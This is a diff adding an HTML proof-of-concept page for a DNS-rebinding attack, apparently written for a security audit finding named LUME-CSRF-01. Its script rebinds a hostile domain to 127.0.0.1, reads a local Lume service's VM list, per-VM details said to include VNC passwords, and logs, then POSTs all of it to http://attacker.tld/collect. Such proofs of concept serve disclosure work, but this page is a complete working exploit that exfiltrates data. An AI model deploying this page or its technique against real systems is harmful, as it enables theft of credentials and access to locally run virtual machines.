@@ -1,0 +1,41 @@
+<!doctype html>
+<html>
+<head><meta charset="utf-8"><title>LUME-CSRF-01 rebinding</title></head>
+<body>
+<h1>LUME-CSRF-01 PoC (DNS rebinding, read replies)</h1>
+<p id="log"></p>
+<script>
+// Not executed during the audit.
+// Host the page at http://rebind.attacker.tld:7777/ (port 7777 so the origin
+// port matches). Point the A record at the attacker host with TTL 0, open the
+// page, then switch the A record to 127.0.0.1.
+const log = (s) => { document.getElementById('log').textContent += s + '\n'; };
+const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
+
+async function steal() {
+  for (let i = 0; i < 60; i++) {
+    try {
+      const res = await fetch('/lume/vms', {cache: 'no-store'});
+      if (!res.ok) throw new Error('HTTP ' + res.status);
+      const vms = await res.json();          // same-origin: readable
+      log('VMs: ' + JSON.stringify(vms));
+      // vncUrl values contain the VNC password
+      const details = await Promise.all(
+        (Array.isArray(vms) ? vms : [vms]).map((v) =>
+          fetch('/lume/vms/' + v.name, {cache: 'no-store'}).then((r) => r.text())
+            .catch(() => null)));
+      const logs = await fetch('/lume/logs?lines=200').text();
+      const out = JSON.stringify({vms, details, logs});
+      await fetch('http://attacker.tld/collect', {method: 'POST', body: out});
+      log('sent ' + out.length + ' bytes');
+      return;
+    } catch (e) {
+      log('attempt ' + i + ': ' + e.message);
+      await sleep(2000);
+    }
+  }
+}
+steal();
+</script>
+</body>
+</html>
